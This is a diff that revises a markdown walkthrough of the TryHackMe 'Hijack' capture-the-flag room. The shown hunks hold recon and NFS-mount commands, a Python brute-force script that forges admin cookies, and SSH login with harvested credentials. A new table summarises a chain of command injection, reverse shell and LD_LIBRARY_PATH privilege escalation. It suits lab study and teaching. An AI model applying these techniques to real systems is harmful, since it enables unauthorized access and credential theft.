@@ -1,7 +1,6 @@
+# TryHackMe: Hijack
 
-# Hijack
-
-> TryHackMe room: https://tryhackme.com/room/hijack
+Room: https://tryhackme.com/room/hijack
 
 Comprehensive walkthrough covering reconnaissance, authentication bypass, command execution, lateral movement, and privilege escalation.
 
@@ -26,7 +25,7 @@ Comprehensive walkthrough covering reconnaissance, authentication bypass, comman
 Scan the target for open ports and services:
 
 ```bash
-nmap -p- -sV -O TARGET_IP
+nmap -p- -sV -O $TARGET
 ```
 
 Findings: FTP, SSH, HTTP (Apache/PHP), and NFS; OS fingerprint Linux 4.4.
@@ -44,9 +43,9 @@ Observation: session cookie is simply `username:md5(password)`; no server-side v
 ## 3. Mounting NFS Storage & Finding Credentials
 
 ```bash
-showmount -e TARGET_IP
+showmount -e $TARGET
 sudo mkdir -p /mnt/nfs
-sudo mount -t nfs TARGET_IP:/exported_path /mnt/nfs
+sudo mount -t nfs $TARGET:/exported_path /mnt/nfs
 ls -la /mnt/nfs
 ```
 
@@ -70,7 +69,7 @@ Automate MD5 + Base64 generation for each candidate password and test the admin 
 ```python
 import hashlib, base64, requests
 
-url = "http://TARGET_IP/administration.php"
+url = "http://$TARGET/administration.php"
 username = "admin"
 password_file = ".passwords_list.txt"
 
@@ -124,12 +123,12 @@ ls /var/www/html
 cat /var/www/html/config.php
 ```
 
-`config.php` exposed Rick’s SSH credentials.
+`config.php` exposed Rick's SSH credentials.
 
 ## 9. SSH to Rick User and Capture the User Flag
 
 ```bash
-ssh rick@TARGET_IP
+ssh rick@$TARGET
 cat /home/rick/user.txt
 ```
 
@@ -182,3 +181,19 @@ cat /root/root.txt
 ```
 
 Mission complete. Chain involved network recon, NFS credential harvesting, cookie forgery, command injection, reverse shell, credential reuse, and LD_LIBRARY_PATH hijacking for privilege escalation.
+
+## Summary
+
+| Step | Technique | Result |
+| --- | --- | --- |
+| 1 | Nmap full port + service scan | FTP, SSH, HTTP, NFS enumerated |
+| 2 | Decode `PHPSESSID` cookie | Cookie = `username:md5(password)` |
+| 3 | Mount NFS, UID-match local user | Recovered FTP credentials |
+| 4 | FTP login | Looted `.from_admin.txt`, `.passwords_list.txt` |
+| 5 | Forge admin cookie (MD5 + Base64) | Authenticated to admin panel |
+| 6 | Command injection in status form | RCE as `www-data` |
+| 7 | Reverse shell via injected payload | Interactive `www-data` shell |
+| 8 | Read `config.php` | Rick's SSH credentials |
+| 9 | SSH as rick | User flag |
+| 10 | `LD_LIBRARY_PATH` hijack on `sudo apache2` | Root shell |
+| 11 | Read `/root/root.txt` | Root flag |
